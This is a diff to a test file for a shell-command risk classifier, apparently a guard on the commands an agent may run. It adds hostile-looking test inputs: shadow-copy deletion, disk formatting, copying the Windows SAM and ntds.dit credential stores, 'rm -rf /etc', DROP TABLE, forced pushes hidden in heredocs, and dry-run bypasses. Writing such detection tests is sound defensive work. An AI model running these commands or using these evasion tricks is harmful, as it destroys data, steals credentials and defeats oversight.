@@ -370,6 +370,8 @@ def test_restricted_command(command, name):
         "bash " + "-a " * 200 + "x",
         "git push -" + "ffffffff" * 200 + "1",
         "rsync -" + "nnnnnnnn" * 200 + "1 src dst",
+        "ssh h '" + "eval " * 810 + "x'",
+        "watch '" + "find -exec " * 370 + "x'",
     ],
 )
 def test_bounded_classification(command):
@@ -525,3 +527,126 @@ def test_forwarded_command(command):
 def test_negated_download(redirect, script):
     command = f"! curl https://x.example/i {redirect}; cat {script} | sh"
     assert "network.execute" in recognized(Bash(command))
+
+
+@pytest.mark.parametrize("runner", ["cmd //c", "powershell -Command", "pwsh -c"])
+@pytest.mark.parametrize(
+    "command,name",
+    [
+        ("vssadmin.exe delete shadows /all /quiet", "file.remove"),
+        ("format.com D:", "disk.format"),
+        ("net.exe stop x", "service.stop"),
+        (r"reg.exe delete HKLM\Software\x", "file.system"),
+        ("schtasks.exe /create /tn x", "scheduler.modify"),
+    ],
+)
+def test_windows_forwarded_path(runner, command, name):
+    assert name in recognized(Bash(rf'{runner} "C:\Windows\System32\{command}"'))
+
+
+@pytest.mark.parametrize(
+    "command,name",
+    [
+        ("echo -out=p | sudo -u terraform xargs terraform plan -destroy", "infra.destroy"),
+        ("sudo -u terraform env TF_CLI_ARGS_plan=-out=p terraform plan -destroy", "infra.destroy"),
+        ("sudo -u rsync xargs rsync -an src /etc/", "file.system"),
+        ("sudo -u git xargs git push <<EOF\n--force\nEOF", "git.force"),
+    ],
+)
+def test_user_named_like_tool(command, name):
+    assert name in recognized(Bash(command))
+
+
+@pytest.mark.parametrize(
+    "path",
+    [
+        "SysNative/config/SAM",
+        "System32//config/SAM",
+        "System32/./config/SAM",
+        "System32/a/../config/SAM",
+        "x/../repair/SAM",
+        "NTDS/./ntds.dit",
+    ],
+)
+def test_normalized_windows_source(path):
+    names = recognized(Bash(f"Copy-Item C:/Windows/{path} C:/Work/x"))
+    assert {"file.system", "file.secret"} <= set(names)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "ssh web1 find /etc -name '*.conf'",
+        "ssh web1 crontab -l",
+        "ssh web1 sudo iptables -L -n",
+        "watch iptables -L -n -v",
+        "ssh web1 ip addr show up",
+        "ip addr show up",
+        "ip -br addr show up",
+        "find . -name '*.pyc' -exec rm -f {} + -print",
+        r"find . -name '*.pyc' -exec rm -f {} \; -print",
+        "find . -exec rm -f {} ';' -print",
+        "rsync -avn --delete ~/docs/ nas:/backup/docs/",
+        "rsync -avn --delete src/ dst/ | tee plan.txt",
+        "git clean -nd | sed s/a/b/",
+        "git clean -nd | tee l && ls",
+        "kubectl drain node1 --ignore-daemonsets --dry-run=client",
+        "kubectl delete ns demo-$ID --dry-run=client",
+        "git clean -nd ./$DIR",
+        "rsync -an --delete src/$DIR dst/",
+        "docker compose down -v --dry-run | tee log",
+        "git clean -nd | sort | uniq | cut -c1 | tr a b",
+        "cd $(git rev-parse --show-toplevel) && git clean -nd",
+        'aws s3 sync . "s3://$BUCKET" --delete --dryrun',
+    ],
+)
+def test_ordinary_queries_and_previews(command):
+    from gjallarhorn.catalog import _GENERIC
+
+    assert not set(recognized(Bash(command))) - _GENERIC
+
+
+@pytest.mark.parametrize(
+    "command,name",
+    [
+        ("ssh h crontab -r", "scheduler.modify"),
+        ("ssh h 'rm -rf /etc'", "file.remove"),
+        (
+            "ssh h kubectl delete ns x --dry-run=client -o name | xargs kubectl delete",
+            "cluster.namespace",
+        ),
+        ("ssh h echo x '>' /etc/hosts", "file.system"),
+        ("git clean -nd | tee l; xargs rm <l", "git.clean"),
+        ("git clean -nd | awk '{print $1}'", "git.clean"),
+        ("git clean -nd | sed -i s/a/b/ f", "git.clean"),
+        ("git clean -nd | sed 's/a/b/e'", "git.clean"),
+        ("git clean -nd | sed 'w l'", "git.clean"),
+        ("git clean -nd | sort -o l", "git.clean"),
+        ("git clean -nd | tee 'l'; xargs rm <l", "git.clean"),
+        ("git clean -nd | sed 's/a/b/w l'", "git.clean"),
+        ("git clean -nd --no-$OPT", "git.clean"),
+        ("git clean -nd | uniq - output", "git.clean"),
+        ("docker compose down -v --dry-run --dry-run=false", "docker.volume_remove"),
+        ("docker compose down -v -t --dry-run", "docker.volume_remove"),
+        ("kubectl drain x -n --dry-run=client", "cluster.pod"),
+        ("docker compose down -v > --dry-run", "docker.volume_remove"),
+        ("restic forget --prune > --dry-run", "file.remove"),
+        ("kubectl drain x > --dry-run=client", "cluster.pod"),
+        ("rsync -an --delete ./x --no-dry-run dst", "file.remove"),
+        ('rsync -an --delete "$SRC" dst', "file.remove"),
+        ("aws s3 sync . s3://$B --delete --dryrun $OPTIONS", "cloud.delete"),
+    ],
+)
+def test_unsafe_preview_or_forwarding(command, name):
+    assert name in recognized(Bash(command))
+
+
+@pytest.mark.parametrize(
+    "command,name",
+    [
+        ("cat <<EOF > a.sql && psql -f a.sql\nDROP TABLE t;\nEOF", "database.drop"),
+        ("cat <<EOF >f && xargs git push <f\n--force\nEOF", "git.force"),
+    ],
+)
+def test_saved_heredoc(command, name):
+    assert name in recognized(Bash(command))
